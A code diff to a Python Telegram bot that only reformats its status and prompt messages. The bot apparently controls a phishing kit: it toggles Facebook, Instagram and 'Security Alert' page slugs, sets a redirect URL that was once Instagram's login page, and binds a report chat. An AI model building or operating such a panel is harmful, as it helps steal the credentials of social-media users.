-                        "━━━━━━━━━━━━━━━━━━━━\n"
-                        f"• 🌐 <b>Base URL:</b> <code>{html.escape(info['base_url'])}</code>\n"
-                        f"• 💬 <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
-                        f"• 📱 <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
-                        f"• 🔗 <b>Security Redirect:</b> <code>{html.escape(cur_redir)}</code>\n"
-                        f"• 📘 <b>Facebook:</b> <code>{'ON' if info['fb_enabled'] else 'OFF'}</code> (<code>{html.escape(info['fb_slug'])}</code>)\n"
-                        f"• 📸 <b>Instagram:</b> <code>{'ON' if info['ig_enabled'] else 'OFF'}</code> (<code>{html.escape(info['ig_slug'])}</code>)\n"
-                        f"• 🛡️ <b>Security Alert:</b> <code>{'ON' if info['sec_enabled'] else 'OFF'}</code> (<code>{html.escape(info['sec_slug'])}</code>)"
+                        "📊 <b>SYSTEM STATUS</b>\n"
+                        "━━━━━━━━━━━━━━━━━━━━\n\n"
+                        "🌐 <b>Domain &amp; Access</b>\n"
+                        f"  • <b>Base URL:</b> <code>{html.escape(info['base_url'])}</code>\n"
+                        f"  • <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
+                        f"  • <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>\n"
+                        f"  • <b>Recovery Phone:</b> <code>{html.escape(mask_phone_number(cur_phone))}</code>\n\n"
+                        "⚡ <b>Service States</b>\n"
+                        f"  • <b>Facebook:</b> <code>{'ON' if info['fb_enabled'] else 'OFF'}</code> (<code>{html.escape(info['fb_slug'])}</code>)\n"
+                        f"  • <b>Instagram:</b> <code>{'ON' if info['ig_enabled'] else 'OFF'}</code> (<code>{html.escape(info['ig_slug'])}</code>)\n"
+                        f"  • <b>Security Alert:</b> <code>{'ON' if info['sec_enabled'] else 'OFF'}</code> (<code>{html.escape(info['sec_slug'])}</code>)"
                     )
                     send_tg_message(token, chat_id, status_msg, reply_markup=build_control_keyboard())
 
@@ -1039,7 +1066,7 @@ def bot_polling_loop() -> None:
                             token,
                             chat_id,
                             "📱 <b>Enter Recovery Phone Number</b>\n"
-                            "━━━━━━━━━━━━━━━━━━━━\n"
+                            "━━━━━━━━━━━━━━━━━━━━\n\n"
                             "Send the phone number only\n"
                             "(example: <code>01712345678</code>).",
                             reply_markup=build_control_keyboard(),
@@ -1055,9 +1082,8 @@ def bot_polling_loop() -> None:
                             token,
                             chat_id,
                             "🔗 <b>Enter Redirect URL</b>\n"
-                            "━━━━━━━━━━━━━━━━━━━━\n"
-                            "Send the full destination URL only\n"
-                            "(example: <code>https://www.instagram.com/accounts/login/</code>).",
+                            "━━━━━━━━━━━━━━━━━━━━\n\n"
+                            "Send the destination URL only.",
                             reply_markup=build_control_keyboard(),
                         )
 
@@ -1070,8 +1096,8 @@ def bot_polling_loop() -> None:
                         token,
                         chat_id,
                         "📌 <b>Report Chat Bound</b>\n"
-                        "━━━━━━━━━━━━━━━━━━━━\n"
-                        f"• 💬 <b>Chat ID:</b> <code>{html.escape(chat_id)}</code>",
+                        "━━━━━━━━━━━━━━━━━━━━\n\n"
+                        f"  • <b>Chat ID:</b> <code>{html.escape(chat_id)}</code>",
                         reply_markup=build_control_keyboard(),
                     )
 
